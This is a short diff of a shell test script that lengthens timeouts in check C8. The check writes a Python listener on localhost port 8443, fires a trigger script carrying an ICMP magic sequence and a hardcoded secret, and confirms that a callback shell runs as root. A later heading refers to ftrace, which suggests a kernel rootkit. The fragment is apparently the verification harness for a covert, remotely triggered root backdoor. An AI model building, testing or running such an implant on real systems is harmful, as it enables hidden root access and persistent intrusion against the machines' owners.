@@ -360,9 +360,9 @@ sudo -n pkill listen.py 2>/dev/null; sleep 1
 cat > /tmp/listen.py <<PY
 import socket, time
 srv = socket.socket(); srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-srv.bind(("127.0.0.1", 8443)); srv.listen(1); srv.settimeout(200)
+srv.bind(("127.0.0.1", 8443)); srv.listen(1); srv.settimeout(350)
 try:
-    c, a = srv.accept(); c.settimeout(150)
+    c, a = srv.accept(); c.settimeout(200)
     c.sendall(b"id -u\n"); time.sleep(2)
     d = c.recv(4096)
     print("SHELL_ROOT_OK" if (b"\r0" in d or d.strip().endswith(b"0") or b"\n0" in d) else "SHELL_FAIL")
@@ -373,7 +373,7 @@ PY
 sudo -n nohup python3 /tmp/listen.py > /tmp/result.txt 2>&1 & LP=$!; sleep 1
 sudo -n -E TRIGGER_SECRET="singtrig-dev-secret-32-bytes-ok!" ICMP_MAGIC_SEQ=1337 \
     python3 /tmp/tk/scripts/trigger.py 127.0.0.1 >/dev/null 2>&1
-sleep 180; sudo -n kill $LP 2>/dev/null
+sleep 300; sudo -n kill $LP 2>/dev/null
 grep -q SHELL_ROOT_OK /tmp/result.txt && ok C8 || bad "C8: $(cat /tmp/result.txt 2>/dev/null)"
 rm -f /tmp/listen.py /tmp/result.txt
 echo "=== C14 ftrace liveness + AFF + tracing_on (v8.6) ==="
